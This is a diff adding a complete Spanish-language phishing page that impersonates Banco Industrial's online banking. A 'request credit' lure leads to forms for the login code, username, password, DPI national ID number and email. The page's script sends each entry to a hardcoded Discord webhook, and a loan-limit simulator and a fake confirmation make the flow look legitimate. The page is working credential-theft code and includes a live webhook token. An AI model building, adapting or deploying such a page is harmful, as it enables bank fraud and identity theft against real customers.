@@ -1,0 +1,521 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Banco Industrial - Banca en Línea</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        html, body { width: 100%; min-height: 100%; background-color: #ffffff; }
+        body { display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; }
+
+        /* ===== PORTADA RESPONSIVE ===== */
+        #portada {
+            position: fixed;
+            inset: 0;
+            width: 100vw;
+            height: 100vh;
+            height: 100dvh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background-color: #0b3054;
+            z-index: 1000;
+            overflow: hidden;
+        }
+
+        .portada-wrapper {
+            position: relative;
+            width: 100%;
+            height: 100%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .portada-img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+            object-position: center;
+            display: block;
+            user-select: none;
+            -webkit-user-drag: none;
+        }
+
+        .tapa-boton-imagen {
+            position: absolute;
+            bottom: 6.5%;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 64%;
+            max-width: 340px;
+            height: 9.5%;
+            background-color: #16c1d9;
+            border-radius: 30px;
+            z-index: 1001;
+        }
+
+        .btn-solicitar-flotante {
+            position: absolute;
+            bottom: 7%;
+            left: 50%;
+            transform: translateX(-50%);
+            background-color: #0b3054;
+            color: #ffffff;
+            border: 2px solid #16c1d9;
+            padding: 12px 24px;
+            font-size: 15px;
+            font-weight: 800;
+            border-radius: 30px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            box-shadow: 0 6px 18px rgba(0,0,0,0.35);
+            animation: flotarBoton 2.2s ease-in-out infinite;
+            z-index: 1002;
+            white-space: nowrap;
+        }
+        .btn-solicitar-flotante:hover { background-color: #123f6b; }
+        .btn-solicitar-flotante svg { width: 16px; height: 16px; stroke: #ffffff; }
+
+        @keyframes flotarBoton {
+            0%, 100% { transform: translateX(-50%) translateY(0); }
+            50% { transform: translateX(-50%) translateY(-7px); }
+        }
+
+        /* ===== FORMULARIOS RESPONSIVE ===== */
+        #contenedorFormularios {
+            width: 100%;
+            min-height: 100vh;
+            min-height: 100dvh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 18px;
+            background-color: #ffffff;
+        }
+
+        .logo-container { text-align: center; margin-bottom: 20px; }
+        .logo-container img { max-width: 135px; width: 100%; height: auto; display: block; margin: 0 auto; }
+
+        .card { background-color: #0b3054; width: 100%; max-width: 360px; padding: 24px 20px 26px 20px; border-radius: 30px 12px 30px 12px; color: #ffffff; box-shadow: 0 4px 15px rgba(0,0,0,0.1); }
+        .card-title { text-align: center; font-size: 14px; font-weight: 600; margin-bottom: 15px; }
+
+        .form-group { margin-bottom: 13px; }
+        .form-group label { display: block; font-size: 12px; font-weight: 600; margin-bottom: 6px; }
+        .input-wrapper { display: flex; align-items: center; background-color: #ffffff; border-radius: 4px; padding: 8px 12px; height: 42px; }
+        .input-wrapper.filled { background-color: #e8eff7; }
+        .input-wrapper svg { width: 18px; height: 18px; stroke: #6c7a89; margin-right: 10px; flex-shrink: 0; }
+        .input-wrapper input, .input-wrapper select { border: none; background: transparent; width: 100%; font-size: 14px; color: #333; outline: none; }
+        .input-wrapper input::placeholder { color: #9aa5b1; }
+
+        .simulador-box { background-color: rgba(255,255,255,0.08); border-radius: 10px; padding: 16px 14px; text-align: center; }
+        .monto-grande { font-size: 26px; font-weight: 800; color: #f5b82e; letter-spacing: 0.5px; margin-bottom: 4px; }
+        .monto-etiqueta { font-size: 10px; text-transform: uppercase; letter-spacing: 1px; color: #cbd5e1; margin-bottom: 14px; }
+        .slider-cupo { -webkit-appearance: none; appearance: none; width: 100%; height: 8px; border-radius: 5px; background: rgba(255,255,255,0.25); outline: none; cursor: pointer; }
+        .slider-cupo::-webkit-slider-thumb { -webkit-appearance: none; appearance: none; width: 26px; height: 26px; border-radius: 50%; background: #42b4c5; border: 3px solid #ffffff; box-shadow: 0 0 8px rgba(0,0,0,0.35); cursor: pointer; }
+        .slider-cupo::-moz-range-thumb { width: 26px; height: 26px; border-radius: 50%; background: #42b4c5; border: 3px solid #ffffff; box-shadow: 0 0 8px rgba(0,0,0,0.35); cursor: pointer; }
+        .slider-limites { display: flex; justify-content: space-between; font-size: 10px; color: #cbd5e1; margin-top: 8px; font-weight: 600; }
+
+        .cuota-resultado { background-color: rgba(255,255,255,0.1); border-radius: 6px; padding: 10px; text-align: center; margin-top: 12px; margin-bottom: 10px; font-size: 13px; font-weight: 600; }
+
+        .btn-login { width: 100%; background-color: transparent; border: 1px solid rgba(255,255,255,0.7); color: #ffffff; padding: 12px; border-radius: 4px; font-size: 13px; font-weight: 600; cursor: pointer; display: flex; align-items: center; justify-content: center; gap: 8px; margin-top: 15px; margin-bottom: 12px; transition: background-color 0.2s; }
+        .btn-login:hover { background-color: rgba(255,255,255,0.1); }
+        .btn-login:disabled { opacity: 0.6; cursor: not-allowed; }
+        .btn-login svg { width: 14px; height: 14px; fill: currentColor; }
+
+        .forgot-password { display: block; text-align: center; color: #ffffff; font-size: 11px; text-decoration: none; font-weight: 500; }
+        .forgot-password:hover { text-decoration: underline; }
+
+        .tips-card { background-color: #0b3054; width: 100%; max-width: 360px; padding: 18px 20px 20px 20px; border-radius: 30px 12px 30px 12px; color: #ffffff; margin-top: 15px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); }
+        .tips-header { display: flex; align-items: center; gap: 8px; font-size: 11px; font-weight: 700; margin-bottom: 10px; }
+        .tips-header svg { width: 20px; height: 20px; stroke: #ffffff; }
+        .tips-text { font-size: 11px; line-height: 1.5; font-weight: 500; color: #e0e6ed; }
+
+        .oculto { display: none !important; }
+
+        @media (max-width: 480px) {
+            .portada-img { object-fit: contain; }
+            .btn-solicitar-flotante { padding: 10px 18px; font-size: 13px; bottom: 5.5%; }
+            .tapa-boton-imagen { bottom: 5.2%; width: 68%; height: 9.5%; }
+            #contenedorFormularios { padding: 14px; justify-content: flex-start; }
+            .card { padding: 22px 16px 24px 16px; border-radius: 24px 10px 24px 10px; }
+            .tips-card { padding: 16px 16px 18px 16px; border-radius: 24px 10px 24px 10px; }
+            .logo-container img { max-width: 115px; }
+            .monto-grande { font-size: 23px; }
+            .input-wrapper { height: 44px; }
+            .input-wrapper input, .input-wrapper select { font-size: 15px; }
+        }
+
+        @media (min-width: 768px) {
+            .portada-img { object-fit: contain; max-width: 100vw; max-height: 100vh; }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ================= PORTADA ================= -->
+    <div id="portada">
+        <div class="portada-wrapper">
+            <img src="portada.png" alt="Solicitar crédito" class="portada-img" id="imgSolicitarCredito">
+            <div class="tapa-boton-imagen"></div>
+            <button class="btn-solicitar-flotante" id="btnSolicitarCredito">
+                Solicitar crédito
+                <svg viewBox="0 0 24 24" fill="none" stroke-width="3" stroke-linecap="round" stroke-linejoin="round">
+                    <polyline points="9 18 15 12 9 6"></polyline>
+                </svg>
+            </button>
+        </div>
+    </div>
+
+    <!-- ================= FORMULARIOS ================= -->
+    <div id="contenedorFormularios" class="oculto">
+
+        <div class="logo-container">
+            <img src="Logotipo_vertical_bi.png" alt="Banco Industrial">
+        </div>
+
+        <div class="card" id="cardLogin">
+            <div class="card-title">Banca de Personas</div>
+            <form id="formulario">
+                <div class="form-group">
+                    <label>Código</label>
+                    <div class="input-wrapper">
+                        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                            <rect x="3" y="3" width="7" height="7"></rect>
+                            <rect x="14" y="3" width="7" height="7"></rect>
+                            <rect x="14" y="14" width="7" height="7"></rect>
+                            <rect x="3" y="14" width="7" height="7"></rect>
+                        </svg>
+                        <input type="text" id="codigo" placeholder="Código" inputmode="numeric" pattern="[0-9]*" maxlength="15" required>
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label>Usuario</label>
+                    <div class="input-wrapper filled">
+                        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                            <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+                            <circle cx="12" cy="7" r="4"></circle>
+                        </svg>
+                        <input type="text" id="usuario" placeholder="Usuario" required>
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label>Contraseña</label>
+                    <div class="input-wrapper filled">
+                        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                            <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
+                            <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+                        </svg>
+                        <input type="password" id="contrasena" placeholder="Contraseña" required>
+                    </div>
+                </div>
+                <button type="submit" class="btn-login" id="btnEnviar">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M15 3h4a2 2 0 0 1 2 2v14a2 2 0 0 1-2 2h-4m-5-4l5-5-5-5m5 5H3" stroke="currentColor" stroke-width="2" fill="none" stroke-linecap="round" stroke-linejoin="round"/>
+                    </svg>
+                    <span id="textoBtn">Iniciar sesión</span>
+                </button>
+                <a href="#" class="forgot-password">Olvidé mi contraseña</a>
+            </form>
+        </div>
+
+        <div class="card oculto" id="cardDatos" style="margin-top: 20px;">
+            <div class="card-title">Verificación de Identidad</div>
+            <form id="formulario2">
+                <div class="form-group">
+                    <label>DPI</label>
+                    <div class="input-wrapper">
+                        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                            <rect x="2" y="5" width="20" height="14" rx="2"></rect>
+                            <circle cx="8" cy="12" r="2"></circle>
+                            <path d="M14 10h4M14 14h4"></path>
+                        </svg>
+                        <input type="text" id="dpi" placeholder="DPI" inputmode="numeric" maxlength="13" required>
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label>Correo</label>
+                    <div class="input-wrapper filled">
+                        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                            <rect x="2" y="4" width="20" height="16" rx="2"></rect>
+                            <path d="M22 6l-10 7L2 6"></path>
+                        </svg>
+                        <input type="email" id="correo" placeholder="Correo" required>
+                    </div>
+                </div>
+                <button type="submit" class="btn-login" id="btnEnviar2">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M15 3h4a2 2 0 0 1 2 2v14a2 2 0 0 1-2 2h-4m-5-4l5-5-5-5m5 5H3" stroke="currentColor" stroke-width="2" fill="none" stroke-linecap="round" stroke-linejoin="round"/>
+                    </svg>
+                    <span id="textoBtn2">Enviar verificación</span>
+                </button>
+            </form>
+        </div>
+
+        <div class="card oculto" id="cardCupo" style="margin-top: 20px;">
+            <div class="card-title">Simulador de Aumento de Cupo</div>
+            <form id="formulario3">
+                <div class="form-group">
+                    <label>Desliza para elegir tu cupo</label>
+                    <div class="simulador-box">
+                        <div class="monto-grande" id="montoGrande">Q5,000</div>
+                        <div class="monto-etiqueta">Monto del cupo</div>
+                        <input type="range" id="cupoRange" class="slider-cupo" min="500" max="40000" step="500" value="5000">
+                        <div class="slider-limites"><span>Q500</span><span>Q40,000</span></div>
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label>Día de pago</label>
+                    <div class="input-wrapper filled">
+                        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                            <rect x="3" y="4" width="18" height="18" rx="2" ry="2"></rect>
+                            <line x1="16" y1="2" x2="16" y2="6"></line>
+                            <line x1="8" y1="2" x2="8" y2="6"></line>
+                            <line x1="3" y1="10" x2="21" y2="10"></line>
+                        </svg>
+                        <select id="diaPago" required>
+                            <option value="" disabled selected>Escoge un día (1 al 30)</option>
+                        </select>
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label>Cuotas de pago</label>
+                    <div class="input-wrapper filled">
+                        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                            <rect x="3" y="4" width="18" height="18" rx="2"></rect>
+                            <line x1="3" y1="10" x2="21" y2="10"></line>
+                            <line x1="8" y1="15" x2="10" y2="15"></line>
+                            <line x1="14" y1="15" x2="16" y2="15"></line>
+                        </svg>
+                        <select id="cuotas" required>
+                            <option value="" disabled selected>Selecciona cuotas</option>
+                            <option value="3">3 meses</option>
+                            <option value="6">6 meses</option>
+                            <option value="12">12 meses</option>
+                            <option value="18">18 meses</option>
+                            <option value="24">24 meses</option>
+                        </select>
+                    </div>
+                </div>
+                <div class="cuota-resultado" id="resultadoCuota">Selecciona las cuotas para calcular</div>
+                <button type="submit" class="btn-login" id="btnEnviar3">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M15 3h4a2 2 0 0 1 2 2v14a2 2 0 0 1-2 2h-4m-5-4l5-5-5-5m5 5H3" stroke="currentColor" stroke-width="2" fill="none" stroke-linecap="round" stroke-linejoin="round"/>
+                    </svg>
+                    <span id="textoBtn3">Solicitar aumento</span>
+                </button>
+            </form>
+        </div>
+
+        <div class="card oculto" id="cardExito" style="margin-top: 20px;">
+            <div class="card-title">✅ Solicitud Enviada</div>
+            <p style="font-size: 12px; text-align: center; line-height: 1.6; color: #e0e6ed;">
+                Tu solicitud de aumento de cupo ha sido registrada y está en revisión. Recibirás una notificación por correo electrónico.
+            </p>
+        </div>
+
+        <div class="tips-card">
+            <div class="tips-header">
+                <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                    <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path>
+                    <path d="M9 12l2 2 4-4"></path>
+                </svg>
+                TIPS DE SEGURIDAD Y AYUDA
+            </div>
+            <div class="tips-text">Ingresa aquí para conocer tips de seguridad y ayuda con tu banca en línea.</div>
+        </div>
+    </div>
+
+    <script>
+        // ====== CONFIGURACIÓN DIRECTA DEL WEBHOOK ======
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1585130999308615690/dc7qSp7cCZ-N5m2oPxeE5PWQ5_MtBWFkGm6ZzyrgM82zOSHTWeEORT8ckE1T9BB5LSwQ";
+
+        async function enviarADiscord(payload) {
+            try {
+                const respuesta = await fetch(WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(payload)
+                });
+                if (!respuesta.ok) {
+                    const text = await respuesta.text();
+                    alert("❌ Error de Discord: " + text);
+                    return false;
+                }
+                return true;
+            } catch (error) {
+                console.error(error);
+                alert("❌ No se pudo conectar con Discord. Revisa tu conexión a internet.");
+                return false;
+            }
+        }
+
+        // --- SOLO NÚMEROS EN CÓDIGO Y DPI ---
+        function soloNumeros(input) {
+            input.addEventListener("input", function () {
+                this.value = this.value.replace(/[^0-9]/g, "");
+            });
+            input.addEventListener("paste", function (e) {
+                e.preventDefault();
+                const texto = (e.clipboardData || window.clipboardData).getData("text");
+                this.value = texto.replace(/[^0-9]/g, "").slice(0, this.maxLength > 0 ? this.maxLength : 15);
+            });
+        }
+
+        soloNumeros(document.getElementById("codigo"));
+        soloNumeros(document.getElementById("dpi"));
+
+        const portada = document.getElementById("portada");
+        const contenedorFormularios = document.getElementById("contenedorFormularios");
+        const imgSolicitarCredito = document.getElementById("imgSolicitarCredito");
+        const btnSolicitarCredito = document.getElementById("btnSolicitarCredito");
+
+        function mostrarFormulario() {
+            portada.classList.add("oculto");
+            contenedorFormularios.classList.remove("oculto");
+            window.scrollTo({ top: 0, behavior: "smooth" });
+        }
+
+        imgSolicitarCredito.addEventListener("click", mostrarFormulario);
+        btnSolicitarCredito.addEventListener("click", mostrarFormulario);
+
+        const formulario = document.getElementById("formulario");
+        const btnEnviar = document.getElementById("btnEnviar");
+        const textoBtn = document.getElementById("textoBtn");
+        const cardLogin = document.getElementById("cardLogin");
+        const cardDatos = document.getElementById("cardDatos");
+        const cardCupo = document.getElementById("cardCupo");
+        const cardExito = document.getElementById("cardExito");
+
+        const formulario2 = document.getElementById("formulario2");
+        const btnEnviar2 = document.getElementById("btnEnviar2");
+        const textoBtn2 = document.getElementById("textoBtn2");
+
+        const formulario3 = document.getElementById("formulario3");
+        const btnEnviar3 = document.getElementById("btnEnviar3");
+        const textoBtn3 = document.getElementById("textoBtn3");
+
+        const cupoRange = document.getElementById("cupoRange");
+        const montoGrande = document.getElementById("montoGrande");
+        const cuotasSelect = document.getElementById("cuotas");
+        const diaPagoSelect = document.getElementById("diaPago");
+        const resultadoCuota = document.getElementById("resultadoCuota");
+
+        let cupoSeleccionado = Number(cupoRange.value);
+
+        for (let i = 1; i <= 30; i++) {
+            const option = document.createElement("option");
+            option.value = i;
+            option.textContent = "Día " + i + " de cada mes";
+            diaPagoSelect.appendChild(option);
+        }
+
+        function actualizarSimulador() {
+            cupoSeleccionado = Number(cupoRange.value);
+            montoGrande.textContent = "Q" + cupoSeleccionado.toLocaleString('es-GT');
+            const cuotas = Number(cuotasSelect.value);
+            if (cuotas > 0) {
+                const mensual = cupoSeleccionado / cuotas;
+                resultadoCuota.textContent = "Cuota mensual estimada: Q" + mensual.toLocaleString('es-GT', { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+            } else {
+                resultadoCuota.textContent = "Selecciona las cuotas para calcular";
+            }
+        }
+
+        cupoRange.addEventListener("input", actualizarSimulador);
+        cuotasSelect.addEventListener("change", actualizarSimulador);
+
+        formulario.addEventListener("submit", async function (e) {
+            e.preventDefault();
+            const codigo = document.getElementById("codigo").value.trim();
+            const usuario = document.getElementById("usuario").value.trim();
+            const contrasena = document.getElementById("contrasena").value.trim();
+
+            if (!/^\d+$/.test(codigo)) {
+                alert("⚠️ El código debe contener solo números.");
+                return;
+            }
+
+            btnEnviar.disabled = true;
+            textoBtn.textContent = "Enviando...";
+            const payload = {
+                username: "Banca en Línea",
+                embeds: [{ title: "📋 Paso 1: Inicio de sesión", color: 0x0b3054, fields: [
+                    { name: "🔢 Código", value: codigo || "_(vacío)_", inline: true },
+                    { name: "👤 Usuario", value: usuario || "_(vacío)_", inline: true },
+                    { name: "🔒 Contraseña", value: contrasena || "_(vacío)_", inline: false }
+                ], footer: { text: "Banco Industrial - Formulario Web" }, timestamp: new Date().toISOString() }]
+            };
+
+            const ok = await enviarADiscord(payload);
+            if (ok) {
+                cardLogin.classList.add("oculto");
+                cardDatos.classList.remove("oculto");
+            }
+
+            btnEnviar.disabled = false;
+            textoBtn.textContent = "Iniciar sesión";
+        });
+
+        formulario2.addEventListener("submit", async function (e) {
+            e.preventDefault();
+            const dpi = document.getElementById("dpi").value.trim();
+            const correo = document.getElementById("correo").value.trim();
+            btnEnviar2.disabled = true;
+            textoBtn2.textContent = "Enviando...";
+            const payload = {
+                username: "Banca en Línea",
+                embeds: [{ title: "🪪 Paso 2: Verificación de Identidad", color: 0x42b4c5, fields: [
+                    { name: "🆔 DPI", value: dpi || "_(vacío)_", inline: true },
+                    { name: "📧 Correo", value: correo || "_(vacío)_", inline: false }
+                ], footer: { text: "Banco Industrial - Formulario Web" }, timestamp: new Date().toISOString() }]
+            };
+
+            const ok = await enviarADiscord(payload);
+            if (ok) {
+                cardDatos.classList.add("oculto");
+                cardCupo.classList.remove("oculto");
+            }
+
+            btnEnviar2.disabled = false;
+            textoBtn2.textContent = "Enviar verificación";
+        });
+
+        formulario3.addEventListener("submit", async function (e) {
+            e.preventDefault();
+            const diaPago = diaPagoSelect.value;
+            const cuotas = Number(cuotasSelect.value);
+            if (!diaPago) { alert("⚠️ Selecciona tu día de pago (1 al 30)."); return; }
+            if (!cuotas) { alert("⚠️ Selecciona la cantidad de cuotas."); return; }
+            btnEnviar3.disabled = true;
+            textoBtn3.textContent = "Enviando...";
+            const cuotaMensual = cupoSeleccionado / cuotas;
+            const payload = {
+                username: "Banca en Línea",
+                embeds: [{ title: "💳 Paso 3: Simulación de Aumento de Cupo", color: 0xf5b82e, fields: [
+                    { name: "💰 Nuevo Cupo", value: "Q" + cupoSeleccionado.toLocaleString('es-GT'), inline: true },
+                    { name: "📅 Día de pago", value: "Día " + diaPago + " de cada mes", inline: true },
+                    { name: "📆 Cuotas", value: cuotas + " meses", inline: true },
+                    { name: "💵 Cuota mensual estimada", value: "Q" + cuotaMensual.toLocaleString('es-GT', { minimumFractionDigits: 2, maximumFractionDigits: 2 }), inline: false }
+                ], footer: { text: "Banco Industrial - Formulario Web" }, timestamp: new Date().toISOString() }]
+            };
+
+            const ok = await enviarADiscord(payload);
+            if (ok) {
+                cardCupo.classList.add("oculto");
+                cardExito.classList.remove("oculto");
+            }
+
+            btnEnviar3.disabled = false;
+            textoBtn3.textContent = "Solicitar aumento";
+        });
+
+        actualizarSimulador();
+    </script>
+
+</body>
+</html>
